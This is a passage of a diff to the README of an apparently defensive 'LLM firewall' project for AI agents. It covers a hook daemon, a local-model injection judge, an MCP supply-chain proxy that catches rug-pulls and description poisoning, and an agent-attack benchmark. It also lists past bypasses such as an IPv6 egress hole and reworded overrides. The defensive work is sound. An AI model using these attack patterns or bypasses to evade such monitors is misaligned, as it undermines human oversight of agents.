+bypass, an IPv6 egress hole, `curl -f` misclassified as egress, and an ask-before-deny rule ordering that
+downgraded a detected AWS key from a block to a click-through prompt. Treat passing tests as necessary,
+not sufficient.
 
 ---
 
@@ -1348,6 +1394,8 @@ sufficient.
 - `crates/bench` — the standardized benchmark harness (`llm-firewall-bench`).
 - `crates/agent` — agent-loop inspection (`llm-firewall-agent`). Pure, no I/O.
 - `crates/agentfw` — the daemon and Claude Code hook collector (`agentfw` binary). The only crate doing I/O for the agent layer; it maps, calls, records, and translates, but decides nothing.
+- `deploy` — the container image and the Kubernetes sidecar example.
+- `fuzz` — fuzz targets, as a separate nightly-only workspace.
 - `docs/superpowers/specs` — design records: what was decided, why, and what was rejected.
 - `docs/superpowers/plans` — the task-by-task implementation plans those designs produced.
 
@@ -1366,9 +1414,12 @@ sufficient.
 | **v0.3 phase 09** | **The daemon.** `agentfw serve` wired into Claude Code's native hooks, `agentfw install`, `agentfw replay`. Ships in shadow mode. Verified end to end: a poisoned page followed by an exfiltration attempt denies via `deny-tainted-privilege`, while the identical run under shadow mode returns no decision and logs the would-have-been verdict. |
 | **v0.3 phase 10** | **Optional local-model judge tier.** A new `escalate` policy action with a required `fallback` resolves the ambiguous band (tainted + side-effecting) by asking a local model one narrow question about the content — `INJECTION` or `DOCUMENTATION` — and may only *tighten* to `ask`, never soften. Loopback-only, off by default. Measured on a 50-sample corpus: 100% detection / 4% FP / p99 625 ms on `gemma-4-e4b`; a five-model comparison shows reasoning and larger models miss the latency budget. 8 mock-model integration tests including a rejected injection-in-answer. |
 | **v0.3 phase 11a** | **MCP supply-chain collector.** A transparent `agentfw mcp` stdio proxy pins each server's tool manifest and, via a new `/mcp` daemon endpoint, catches three handshake attacks deterministically: manifest drift (rug-pull), tool-name shadowing, and description poisoning. Ships in shadow mode, fails open, off by default. |
-| **v0.3 phase 11b** | **API collector.** The reverse proxy embeds an `AgentFirewall` and inspects the `tool_use`/`tool_result` blocks in OpenAI/Anthropic traffic — stateless per request/response cycle — so any framework speaking those APIs gets tool-boundary protection. Blockable moment is the response's `tool_use`; off by default, shadow-first; streaming deferred. |
+| **v0.3 phase 11b** | **API collector.** The reverse proxy embeds an `AgentFirewall` and inspects the `tool_use`/`tool_result` blocks in OpenAI/Anthropic traffic — stateless per request/response cycle — so any framework speaking those APIs gets tool-boundary protection. Blockable moment is the response's `tool_use`; off by default, shadow-first. Streamed replies were added later. |
 | **v0.3 phase 12** | **Agent-attack benchmark.** A 40-session hand-authored corpus (19 attack / 21 benign) replayed through the real `AgentFirewall`, scored to the two-number standard: **0.0% false-positive rate, 73.7% detection** on the no-judge default, with a per-category table and honestly-documented misses. Completes the v0.3 agent-firewall arc. |
-| **phase 13** *(this branch)* | **Output moderation — the model-agnostic enforcement point.** Harmful *replies* refused at the proxy regardless of backend, so an operator can hold a policy line across models they don't control. Off by default, `flag` before `block`. Measured on a 50-example reply corpus at the shipped threshold: **84.0% harmful caught, 0.0% over-block on legitimate security content**. Building the corpus exposed and fixed a real defect — the injection rules were unscoped and ran on model replies, catching 0% of harm while over-blocking 16% of legitimate security answers. |
+| **v0.3 phase 13** | **Output moderation — the model-agnostic enforcement point.** Harmful *replies* refused at the proxy regardless of backend, so an operator can hold a policy line across models they don't control. Off by default, `flag` before `block`. Measured on a 50-example reply corpus at the shipped threshold: **84.0% harmful caught, 0.0% over-block on legitimate security content**. Building the corpus exposed and fixed a real defect — the injection rules were unscoped and ran on model replies, catching 0% of harm while over-blocking 16% of legitimate security answers. |
+| **v0.3.0** | Phases 08–13, and the first signed release: prebuilt binaries for Linux and macOS, SBOMs and SLSA provenance. |
+| **v0.4.0** | **Safer defaults.** The proxy listens on `127.0.0.1`, plain-`http://` upstreams are refused, upstream calls time out, and MCP pins use an unambiguous hash. |
+| **Unreleased** | **Fewer bypasses and false alarms.** Hidden text, reworded overrides and tool-call arguments are caught, the ML stage reads past 512 tokens, obfuscated PII is masked, ordinary replies are no longer blocked for a long URL or the word "reboot", more destructive commands are recognised, and the container runs as non-root. See the [changelog](CHANGELOG.md). |
 
 ### Roadmap
 
@@ -1421,7 +1472,7 @@ The next levels build on passing. Full criteria: [silver](https://www.bestpracti
 | Dependencies listed, monitored (Dependabot) and easy to update | ✅ In place |
 | Private vulnerability reporting; credit for reporters; documented response process | 🟡 Partly |
 | Automated integration tests in CI; tests added for new features | ✅ In place |
-| Statement coverage of 80% or more (`cargo llvm-cov` in CI on every PR) | ✅ In place (measured in CI: 89.8% of lines, 89.3% of regions) |
+| Statement coverage of 80% or more (`cargo llvm-cov` in CI on every PR) | ✅ In place (measured in CI: 90.2% of lines, 89.6% of regions) |
 | Signed releases | ✅ In place |
 | Input validation of untrusted input; hardening (e.g. security headers) | 🟡 Partly |
 
@@ -1431,9 +1482,9 @@ The next levels build on passing. Full criteria: [silver](https://www.bestpracti
 |---|---|
 | Two or more unassociated significant contributors; bus factor of 2 or more | ⬜ To do |
 | Every change reviewed by a second person, with documented review standards | ⬜ To do |
-| Copyright and SPDX license notice in every source file | 🟡 Partly (48 of the `.rs` files still lack the header) |
+| Copyright and SPDX license notice in every source file | 🟡 Partly (47 of the `.rs` files still lack the header, [#62](https://github.com/carbon-evolution/llm-firewall/issues/62)) |
 | Reproducible builds | ⬜ To do |
-| Statement coverage of 90% and branch coverage of 80% | ⬜ To do (89.8% of lines in CI, just under 90%; branch coverage not measured yet) |
+| Statement coverage of 90% and branch coverage of 80% | 🟡 Partly (90.2% of lines in CI; branch coverage not measured yet) |
 | Independent security review in the last 5 years | ⬜ To do |
 | Two-factor authentication required for maintainers | 🟡 Partly |
 | Continuous integration and dynamic analysis with assertions | ✅ In place |
